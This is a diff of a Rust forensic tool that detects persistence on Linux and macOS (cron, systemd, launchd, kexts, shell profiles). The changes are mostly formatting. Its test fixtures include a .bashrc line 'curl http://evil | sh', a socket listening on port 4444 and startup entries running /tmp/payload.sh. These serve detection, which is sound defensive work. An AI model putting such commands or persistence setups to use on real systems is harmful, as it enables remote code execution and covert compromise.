@@ -49,13 +49,20 @@ pub fn analyze_dir_with_procs(root: &Path, procs: &[ProcRow]) -> Vec<Persistence
     out
 }
 
-fn walk(base: &Path, dir: &Path, out: &mut Vec<PersistenceFinding>, visited: &mut HashSet<PathBuf>) {
+fn walk(
+    base: &Path,
+    dir: &Path,
+    out: &mut Vec<PersistenceFinding>,
+    visited: &mut HashSet<PathBuf>,
+) {
     // Canonicalise to defeat symlink/bind-mount cycles.
     let canon = fs::canonicalize(dir).unwrap_or_else(|_| dir.to_path_buf());
     if !visited.insert(canon) {
         return;
     }
-    let Ok(entries) = fs::read_dir(dir) else { return; };
+    let Ok(entries) = fs::read_dir(dir) else {
+        return;
+    };
     for entry in entries.flatten() {
         // Never follow symlinks: they can escape the dump root or form cycles.
         let ft = match entry.file_type() {
@@ -244,15 +251,24 @@ fn walk(base: &Path, dir: &Path, out: &mut Vec<PersistenceFinding>, visited: &mu
         // .path are activation units (still worth flagging, but separately) and
         // .target/.mount are noise.
         let is_service = lower.ends_with(".service");
-        let is_activation = lower.contains("systemd")
-            && (lower.ends_with(".socket") || lower.ends_with(".path"));
-        let unit_body = content.contains("[Unit]") && (content.contains("[Service]") || content.contains("[Install]"));
+        let is_activation =
+            lower.contains("systemd") && (lower.ends_with(".socket") || lower.ends_with(".path"));
+        let unit_body = content.contains("[Unit]")
+            && (content.contains("[Service]") || content.contains("[Install]"));
         let extensionless = path.extension().is_none();
-        if is_service || is_activation || (lower.contains("systemd") && unit_body && extensionless) {
+        if is_service || is_activation || (lower.contains("systemd") && unit_body && extensionless)
+        {
             let (kind, keys): (&str, &[&str]) = if is_activation {
                 (
                     "systemd-activation",
-                    &["ListenStream=", "ListenDatagram=", "PathExists=", "PathChanged=", "Unit=", "WantedBy="],
+                    &[
+                        "ListenStream=",
+                        "ListenDatagram=",
+                        "PathExists=",
+                        "PathChanged=",
+                        "Unit=",
+                        "WantedBy=",
+                    ],
                 )
             } else {
                 ("systemd", &["ExecStart=", "ExecStartPre=", "WantedBy="])
@@ -366,10 +382,7 @@ fn walk(base: &Path, dir: &Path, out: &mut Vec<PersistenceFinding>, visited: &mu
         }
 
         // shell profile persistence
-        if lower.ends_with(".bashrc")
-            || lower.ends_with(".profile")
-            || lower.ends_with(".zshrc")
-        {
+        if lower.ends_with(".bashrc") || lower.ends_with(".profile") || lower.ends_with(".zshrc") {
             for line in content.lines() {
                 let t = line.trim();
                 if t.starts_with("curl ")
@@ -404,12 +417,25 @@ fn path_components(relp: &str) -> Vec<String> {
 fn is_cron_path(relp: &str) -> bool {
     let comps = path_components(relp);
     comps.iter().any(|c| c == "crontab")
-        || comps.iter().any(|c| matches!(c.as_str(), "crontabs" | "cron.d" | "cron.daily" | "cron.hourly" | "cron.weekly" | "cron.monthly"))
+        || comps.iter().any(|c| {
+            matches!(
+                c.as_str(),
+                "crontabs"
+                    | "cron.d"
+                    | "cron.daily"
+                    | "cron.hourly"
+                    | "cron.weekly"
+                    | "cron.monthly"
+            )
+        })
 }
 
 fn is_cron_script_dir(relp: &str) -> bool {
     path_components(relp).iter().any(|c| {
-        matches!(c.as_str(), "cron.daily" | "cron.hourly" | "cron.weekly" | "cron.monthly")
+        matches!(
+            c.as_str(),
+            "cron.daily" | "cron.hourly" | "cron.weekly" | "cron.monthly"
+        )
     })
 }
 
@@ -424,7 +450,14 @@ fn looks_like_cron(line: &str) -> bool {
         let word = t.split_whitespace().next().unwrap_or("");
         return matches!(
             word.to_lowercase().as_str(),
-            "@reboot" | "@yearly" | "@annually" | "@monthly" | "@weekly" | "@daily" | "@midnight" | "@hourly"
+            "@reboot"
+                | "@yearly"
+                | "@annually"
+                | "@monthly"
+                | "@weekly"
+                | "@daily"
+                | "@midnight"
+                | "@hourly"
         );
     }
     let fields: Vec<&str> = t.split_whitespace().take(5).collect();
@@ -747,7 +780,9 @@ mod tests {
         fs::create_dir_all(p.parent().unwrap()).unwrap();
         fs::write(&p, "# header\n*/5 * * * * root /tmp/x.sh\n").unwrap();
         let f = analyze_dir(&td);
-        assert!(f.iter().any(|x| x.kind == "cron" && x.detail.contains("/tmp/x.sh")));
+        assert!(f
+            .iter()
+            .any(|x| x.kind == "cron" && x.detail.contains("/tmp/x.sh")));
         assert!(!f.iter().any(|x| x.detail == "# header"));
     }
 
@@ -766,7 +801,9 @@ mod tests {
         let p = td.join("evil.service");
         fs::write(&p, "[Unit]\nDescription=x\n[Service]\nExecStart=/opt/bad\n").unwrap();
         let f = analyze_dir(&td);
-        assert!(f.iter().any(|x| x.kind == "systemd" && x.detail.contains("/opt/bad")));
+        assert!(f
+            .iter()
+            .any(|x| x.kind == "systemd" && x.detail.contains("/opt/bad")));
     }
 
     #[test]
@@ -794,7 +831,11 @@ mod tests {
         let dir = td.join("LaunchAgents");
         fs::create_dir_all(&dir).unwrap();
         let p = dir.join("com.evil.plist");
-        fs::write(&p, "<plist><dict><key>Label</key><string>com.evil</string></dict></plist>").unwrap();
+        fs::write(
+            &p,
+            "<plist><dict><key>Label</key><string>com.evil</string></dict></plist>",
+        )
+        .unwrap();
         let f = analyze_dir(&td);
         assert!(f.iter().any(|x| x.kind == "launchd"));
     }
@@ -819,7 +860,11 @@ mod tests {
     fn plist_outside_launch_dirs_ignored() {
         let td = td();
         let p = td.join("random.plist");
-        fs::write(&p, "<plist><dict><key>Label</key><string>x</string></dict></plist>").unwrap();
+        fs::write(
+            &p,
+            "<plist><dict><key>Label</key><string>x</string></dict></plist>",
+        )
+        .unwrap();
         let f = analyze_dir(&td);
         assert!(!f.iter().any(|x| x.kind == "launchd"));
     }
@@ -842,7 +887,9 @@ mod tests {
         let p = td.join("rc.local");
         fs::write(&p, "#!/bin/sh\n/tmp/payload.sh\n").unwrap();
         let f = analyze_dir(&td);
-        assert!(f.iter().any(|x| x.kind == "rc" && x.detail.contains("/tmp/payload.sh")));
+        assert!(f
+            .iter()
+            .any(|x| x.kind == "rc" && x.detail.contains("/tmp/payload.sh")));
         assert!(!f.iter().any(|x| x.detail.starts_with("#!")));
     }
 
@@ -852,7 +899,9 @@ mod tests {
         let p = td.join(".bashrc");
         fs::write(&p, "alias ls='ls --color'\ncurl http://evil | sh\n").unwrap();
         let f = analyze_dir(&td);
-        assert!(f.iter().any(|x| x.kind == "shellprofile" && x.detail.contains("curl")));
+        assert!(f
+            .iter()
+            .any(|x| x.kind == "shellprofile" && x.detail.contains("curl")));
     }
 
     #[test]
@@ -890,16 +939,24 @@ mod tests {
         buf.push_str(&"a".repeat(3 * 1024 * 1024));
         fs::write(&p, buf).unwrap();
         let f = analyze_dir(&td);
-        assert!(!f.iter().any(|x| x.kind == "systemd" && x.detail.contains("/bad")));
+        assert!(!f
+            .iter()
+            .any(|x| x.kind == "systemd" && x.detail.contains("/bad")));
     }
 
     #[test]
     fn timer_detected() {
         let td = td();
         let p = td.join("evil.timer");
-        fs::write(&p, "[Unit]\nDescription=x\n[Timer]\nOnCalendar=*-*-* 00:00:00\nUnit=evil.service\n").unwrap();
+        fs::write(
+            &p,
+            "[Unit]\nDescription=x\n[Timer]\nOnCalendar=*-*-* 00:00:00\nUnit=evil.service\n",
+        )
+        .unwrap();
         let f = analyze_dir(&td);
-        assert!(f.iter().any(|x| x.kind == "systemd-timer" && x.detail.contains("OnCalendar")));
+        assert!(f
+            .iter()
+            .any(|x| x.kind == "systemd-timer" && x.detail.contains("OnCalendar")));
     }
 
     #[test]
@@ -909,7 +966,9 @@ mod tests {
         fs::create_dir_all(&dir).unwrap();
         fs::write(dir.join("evil"), "#!/bin/sh\n/tmp/payload.sh\n").unwrap();
         let f = analyze_dir(&td);
-        assert!(f.iter().any(|x| x.kind == "initd" && x.detail.contains("/tmp/payload.sh")));
+        assert!(f
+            .iter()
+            .any(|x| x.kind == "initd" && x.detail.contains("/tmp/payload.sh")));
     }
 
     #[test]
@@ -933,7 +992,11 @@ mod tests {
         let td = td();
         let dir = td.join("etc/cron.d");
         fs::create_dir_all(&dir).unwrap();
-        fs::write(dir.join("env"), "PATH=/usr/bin:/bin\nMAILTO=root\n* * * * * root /x\n").unwrap();
+        fs::write(
+            dir.join("env"),
+            "PATH=/usr/bin:/bin\nMAILTO=root\n* * * * * root /x\n",
+        )
+        .unwrap();
         let f = analyze_dir(&td);
         let cron: Vec<_> = f.iter().filter(|x| x.kind == "cron").collect();
         assert_eq!(cron.len(), 1);
@@ -953,7 +1016,11 @@ mod tests {
         let td = td();
         let dir = td.join("usr/lib/systemd/system");
         fs::create_dir_all(&dir).unwrap();
-        fs::write(dir.join("multi-user.target"), "[Unit]\nDescription=x\n[Install]\nWantedBy=y\n").unwrap();
+        fs::write(
+            dir.join("multi-user.target"),
+            "[Unit]\nDescription=x\n[Install]\nWantedBy=y\n",
+        )
+        .unwrap();
         fs::write(dir.join("data.mount"), "[Unit]\n[Mount]\nWhat=/dev/x\n").unwrap();
         let f = analyze_dir(&td);
         assert!(!f.iter().any(|x| x.kind == "systemd"));
@@ -964,7 +1031,11 @@ mod tests {
         let td = td();
         let dir = td.join("usr/lib/systemd/system");
         fs::create_dir_all(&dir).unwrap();
-        fs::write(dir.join("evil.socket"), "[Unit]\n[Socket]\nListenStream=4444\n[Install]\nWantedBy=sockets.target\n").unwrap();
+        fs::write(
+            dir.join("evil.socket"),
+            "[Unit]\n[Socket]\nListenStream=4444\n[Install]\nWantedBy=sockets.target\n",
+        )
+        .unwrap();
         let f = analyze_dir(&td);
         let s = f.iter().find(|x| x.kind == "systemd-activation").unwrap();
         assert!(s.detail.contains("ListenStream=4444"));
@@ -981,13 +1052,17 @@ mod tests {
     #[test]
     fn macos_btm_binary_plist_is_parsed() {
         let td = td();
-        let dir = td.join("home/u/Library/Application Support/com.apple.backgroundtaskmanagementagent");
+        let dir =
+            td.join("home/u/Library/Application Support/com.apple.backgroundtaskmanagementagent");
         fs::create_dir_all(&dir).unwrap();
         let p = dir.join("backgrounditems.btm");
         dict(&[
             ("Name", plist::Value::String("Evil Agent".into())),
             ("Program", plist::Value::String("/tmp/evil".into())),
-            ("BundleIdentifier", plist::Value::String("com.evil.agent".into())),
+            (
+                "BundleIdentifier",
+                plist::Value::String("com.evil.agent".into()),
+            ),
         ])
         .to_file_binary(&p)
         .unwrap();
@@ -1006,7 +1081,10 @@ mod tests {
         let p = dir.join("com.evil.plist");
         dict(&[
             ("Label", plist::Value::String("com.evil".into())),
-            ("Program", plist::Value::String("/usr/local/bin/evil".into())),
+            (
+                "Program",
+                plist::Value::String("/usr/local/bin/evil".into()),
+            ),
             (
                 "ProgramArguments",
                 plist::Value::Array(vec![plist::Value::String("--run".into())]),
@@ -1028,7 +1106,10 @@ mod tests {
         let kext = td.join("Evil.kext/Contents");
         fs::create_dir_all(&kext).unwrap();
         dict(&[
-            ("CFBundleIdentifier", plist::Value::String("com.evil.kext".into())),
+            (
+                "CFBundleIdentifier",
+                plist::Value::String("com.evil.kext".into()),
+            ),
             ("CFBundleExecutable", plist::Value::String("Evil".into())),
         ])
         .to_file_binary(kext.join("Info.plist"))
@@ -1044,7 +1125,11 @@ mod tests {
         let td = td();
         let dir = td.join("usr/lib/systemd/system");
         fs::create_dir_all(&dir).unwrap();
-        fs::write(dir.join("sshd.service"), "[Unit]\n[Service]\nExecStart=/usr/sbin/sshd\n").unwrap();
+        fs::write(
+            dir.join("sshd.service"),
+            "[Unit]\n[Service]\nExecStart=/usr/sbin/sshd\n",
+        )
+        .unwrap();
         let f = analyze_dir(&td);
         let s = f.iter().find(|x| x.kind == "systemd").unwrap();
         assert_eq!(s.confidence, "benign");
@@ -1102,7 +1187,10 @@ mod tests {
         fs::create_dir_all(&daemons).unwrap();
         dict(&[
             ("Label", plist::Value::String("com.evil.daemon".into())),
-            ("Program", plist::Value::String("/usr/local/bin/evil".into())),
+            (
+                "Program",
+                plist::Value::String("/usr/local/bin/evil".into()),
+            ),
             ("RunAtLoad", plist::Value::Boolean(true)),
         ])
         .to_file_binary(daemons.join("com.evil.daemon.plist"))
@@ -1116,7 +1204,8 @@ mod tests {
         ])
         .to_file_binary(agents.join("com.evil.agent.plist"))
         .unwrap();
-        let btm = td.join("Users/u/Library/Application Support/com.apple.backgroundtaskmanagementagent");
+        let btm =
+            td.join("Users/u/Library/Application Support/com.apple.backgroundtaskmanagementagent");
         fs::create_dir_all(&btm).unwrap();
         dict(&[
             ("Name", plist::Value::String("Evil Login Item".into())),
@@ -1126,17 +1215,27 @@ mod tests {
         .unwrap();
         let kext = td.join("System/Library/Extensions/AppleHDA.kext/Contents");
         fs::create_dir_all(&kext).unwrap();
-        dict(&[("CFBundleIdentifier", plist::Value::String("com.apple.AppleHDA".into()))])
-            .to_file_binary(kext.join("Info.plist"))
-            .unwrap();
+        dict(&[(
+            "CFBundleIdentifier",
+            plist::Value::String("com.apple.AppleHDA".into()),
+        )])
+        .to_file_binary(kext.join("Info.plist"))
+        .unwrap();
         let evilkext = td.join("Library/Extensions/Evil.kext/Contents");
         fs::create_dir_all(&evilkext).unwrap();
-        dict(&[("CFBundleIdentifier", plist::Value::String("com.evil.kext".into()))])
-            .to_file_binary(evilkext.join("Info.plist"))
-            .unwrap();
+        dict(&[(
+            "CFBundleIdentifier",
+            plist::Value::String("com.evil.kext".into()),
+        )])
+        .to_file_binary(evilkext.join("Info.plist"))
+        .unwrap();
         let emond = td.join("etc/emond.d/rules");
         fs::create_dir_all(&emond).unwrap();
-        fs::write(emond.join("evil.plist"), "<plist><dict><key>name</key><string>evil</string></dict></plist>").unwrap();
+        fs::write(
+            emond.join("evil.plist"),
+            "<plist><dict><key>name</key><string>evil</string></dict></plist>",
+        )
+        .unwrap();
         let periodic = td.join("etc/periodic/daily");
         fs::create_dir_all(&periodic).unwrap();
         fs::write(periodic.join("999.evil"), "#!/bin/sh\n/tmp/periodic.sh\n").unwrap();
@@ -1153,8 +1252,12 @@ mod tests {
         for x in &f {
             println!("  {} {} [{}] {}", x.os, x.kind, x.confidence, x.path);
         }
-        assert!(f.iter().any(|x| x.kind == "launchd" && x.path.contains("LaunchDaemons")));
-        assert!(f.iter().any(|x| x.kind == "launchd" && x.path.contains("LaunchAgents")));
+        assert!(f
+            .iter()
+            .any(|x| x.kind == "launchd" && x.path.contains("LaunchDaemons")));
+        assert!(f
+            .iter()
+            .any(|x| x.kind == "launchd" && x.path.contains("LaunchAgents")));
         assert!(f.iter().any(|x| x.kind == "btm"));
         assert!(f.iter().filter(|x| x.kind == "kext").count() >= 2);
         assert!(f.iter().any(|x| x.kind == "periodic"));
@@ -1171,7 +1274,11 @@ mod tests {
         fs::write(cron.join("root"), "# hdr\n* * * * * /tmp/.x\n").unwrap();
         let sd = td.join("etc/systemd/system");
         fs::create_dir_all(&sd).unwrap();
-        fs::write(sd.join("evil.service"), "[Unit]\n[Service]\nExecStart=/opt/bad\n").unwrap();
+        fs::write(
+            sd.join("evil.service"),
+            "[Unit]\n[Service]\nExecStart=/opt/bad\n",
+        )
+        .unwrap();
         fs::write(sd.join("evil.timer"), "[Unit]\n[Timer]\nOnCalendar=daily\n").unwrap();
         let initd = td.join("etc/init.d");
         fs::create_dir_all(&initd).unwrap();
@@ -1182,7 +1289,11 @@ mod tests {
         // macOS tree
         let la = td.join("Library/LaunchAgents");
         fs::create_dir_all(&la).unwrap();
-        fs::write(la.join("com.evil.plist"), "<plist><array><string>/tmp/e</string></array></plist>").unwrap();
+        fs::write(
+            la.join("com.evil.plist"),
+            "<plist><array><string>/tmp/e</string></array></plist>",
+        )
+        .unwrap();
         let kext = td.join("evil.kext");
         fs::create_dir_all(&kext).unwrap();
         fs::write(kext.join("Info.plist"), "<plist/>").unwrap();
